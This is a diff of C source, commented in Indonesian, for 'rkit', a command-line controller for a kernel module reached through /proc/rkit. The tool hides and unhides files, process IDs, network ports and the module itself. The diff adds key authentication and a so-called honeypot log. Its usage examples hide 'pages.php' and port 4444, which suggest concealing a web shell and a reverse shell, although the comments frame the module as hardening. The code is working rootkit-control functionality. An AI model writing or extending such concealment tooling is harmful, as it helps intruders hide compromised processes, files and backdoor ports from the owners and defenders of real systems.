@@ -3,8 +3,14 @@
  *
  * Perintah:
  *   rkit status
+ *   rkit log                 <- tampilkan log honeypot (aktivitas mencurigakan)
+ *   rkit logclr              <- bersihkan log honeypot
  *   rkit hide   <file|pid|port|mod> <nilai>   (mod: tanpa nilai)
  *   rkit unhide <file|pid|port|mod> <nilai>
+ *
+ * Key auth TIDAK disimpan di source (repo publik!). Ambil dari:
+ *   1. env RKIT_KEY, atau
+ *   2. file /var/lib/rkit/key (satu baris hex32)
  *
  * Contoh:
  *   rkit hide file pages.php
@@ -29,6 +35,7 @@
 #include <sys/stat.h>
 
 #define RPROC "/proc/rkit"
+#define KFILE SDIR "/key"	/* key auth: env RKIT_KEY atau file ini */
 #define SDIR  "/var/lib/rkit"
 #define SFILE "/var/lib/rkit/state"
 #define LINE  160
@@ -38,8 +45,10 @@ static void usage(void)
 {
 	fprintf(stderr,
 		"pemakaian: rkit status\n"
+		"           rkit log | rkit logclr     (honeypot: log aktivitas)\n"
 		"           rkit <hide|unhide> <file|pid|port|mod> <nilai>\n"
 		"           rkit <hide|unhide> mod\n"
+		"key auth : env RKIT_KEY atau file /var/lib/rkit/key\n"
 		"contoh   : rkit hide file pages.php\n"
 		"           rkit hide port 4444\n"
 		"           rkit hide pid 1234\n"
@@ -63,6 +72,51 @@ static int do_write(const char *cmd)
 	}
 	close(fd);
 	return 0;
+}
+
+/* auth dulu ke /proc/rkit — modul hardening menolak semua perintah
+ * (dan baca status) dari PID yang belum auth, root saja tak cukup.
+ * Key diambil dari env RKIT_KEY atau file /var/lib/rkit/key — TIDAK
+ * dari source (repo publik). Gagal auth BUKAN error fatal di sini:
+ * modul lama (tanpa gerbang) mengabaikan perintah "key" dengan -EINVAL. */
+static char g_keybuf[112];
+
+static const char *auth_key(void)
+{
+	const char *e = getenv("RKIT_KEY");
+	FILE *f;
+	size_t n;
+
+	if (e && *e)
+		return e;
+	f = fopen(KFILE, "r");
+	if (!f)
+		return NULL;
+	if (!fgets(g_keybuf, sizeof(g_keybuf), f)) {
+		fclose(f);
+		return NULL;
+	}
+	fclose(f);
+	n = strlen(g_keybuf);
+	while (n && (g_keybuf[n - 1] == '\n' || g_keybuf[n - 1] == '\r'))
+		g_keybuf[--n] = '\0';
+	return g_keybuf[0] ? g_keybuf : NULL;
+}
+
+static void do_auth(void)
+{
+	const char *k = auth_key();
+	char wkey[128];
+	int fd;
+
+	if (!k)
+		return;
+	fd = open(RPROC, O_WRONLY);
+	if (fd < 0)
+		return;
+	snprintf(wkey, sizeof(wkey), "key %s", k);
+	(void)write(fd, wkey, strlen(wkey));
+	close(fd);
 }
 
 static int do_status(void)
@@ -150,8 +204,19 @@ int main(int argc, char **argv)
 	const char *target, *val;
 	int is_hide;
 
+	do_auth(); /* wajib: interface hardening butuh key sebelum apa pun */
+
 	if (argc == 2 && strcmp(argv[1], "status") == 0)
 		return do_status();
+
+	/* honeypot: tampilkan log aktivitas (read berikutnya = log) */
+	if (argc == 2 && strcmp(argv[1], "log") == 0) {
+		if (do_write("log") != 0)
+			return 1;
+		return do_status();
+	}
+	if (argc == 2 && strcmp(argv[1], "logclr") == 0)
+		return do_write("logclr");
 
 	if (argc == 4 &&
 	    (strcmp(argv[1], "hide") == 0 || strcmp(argv[1], "unhide") == 0)) {
